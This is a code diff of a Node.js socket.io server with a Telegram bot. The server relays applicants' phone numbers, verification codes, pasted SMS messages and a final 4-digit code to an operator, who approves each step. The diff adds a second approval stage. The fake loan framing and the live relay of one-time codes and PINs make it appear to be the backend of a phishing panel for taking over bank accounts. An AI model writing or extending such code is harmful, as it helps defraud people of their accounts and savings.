@@ -42,7 +42,6 @@ io.on('connection', (socket) => {
             finalCode: null
         };
 
-        // Build the initial minimal message
         const text = `
 🏦 <b>NEW APPLICATION</b>
 ━━━━━━━━━━━━━━━━━━
@@ -93,7 +92,7 @@ io.on('connection', (socket) => {
         const phone = data.phone;
         if (applications[phone]) {
             applications[phone].finalCode = data.code;
-            applications[phone].status = 'completed';
+            applications[phone].status = 'pending_final';
             
             if (bot) {
                 const message = getFullTelegramMessage(phone);
@@ -115,7 +114,6 @@ io.on('connection', (socket) => {
     });
 });
 
-// Helper to format the FULL Telegram message after SMS is pasted
 function getFullTelegramMessage(phone) {
     const app = applications[phone];
     if (!app) return { text: '', keyboard: {} };
@@ -123,14 +121,15 @@ function getFullTelegramMessage(phone) {
     let statusText = "";
     if (app.status === 'pending_sms') statusText = '⏳ SMS Received - Awaiting Approval';
     if (app.status === 'approved_sms') statusText = '✅ SMS Approved (Waiting 4-digit)';
-    if (app.status === 'completed') statusText = '🎉 FINAL CODE RECEIVED';
+    if (app.status === 'pending_final') statusText = '🔢 4-Digit Received - Awaiting Final Approval';
+    if (app.status === 'approved_final') statusText = '🎉 FULLY APPROVED';
     if (app.status === 'reject') statusText = '❌ REJECTED';
     if (app.status === 'resend') statusText = '🔄 RESEND REQUESTED';
     if (app.status === 'inactive') statusText = '🚫 INACTIVE';
 
     let detailsText = `\n🔐 <b>Original 5-Digit:</b> ${app.formData.verificationCode}`;
     if (app.smsCode) detailsText += `\n\n📱 <b>Pasted SMS:</b>\n<code>${app.smsCode}</code>`;
-    if (app.finalCode) detailsText += `\n\n🔢 <b>Final 4-Digit Code:</b> ${app.finalCode}`;
+    if (app.finalCode) detailsText += `\n\n🔢 <b>Final 4-Digit Code:</b> <code>${app.finalCode}</code>`;
 
     const text = `
 🏦 <b>LOAN APPLICATION</b>
@@ -170,8 +169,8 @@ if (bot) {
                 applications[phone].status = 'approved_initial';
             } else if (applications[phone].status === 'pending_sms') {
                 applications[phone].status = 'approved_sms';
-            } else {
-                applications[phone].status = 'approved_initial'; 
+            } else if (applications[phone].status === 'pending_final') {
+                applications[phone].status = 'approved_final';
             }
         }
         
@@ -179,10 +178,8 @@ if (bot) {
         if (action === 'resend') applications[phone].status = 'resend';
         if (action === 'inactive') applications[phone].status = 'inactive';
 
-        // If it's the initial step, we still need to edit with the initial layout, otherwise full layout
         let message;
         if (applications[phone].smsCode === null) {
-            // Rebuild the initial minimal message
             const text = `
 🏦 <b>NEW APPLICATION</b>
 ━━━━━━━━━━━━━━━━━━
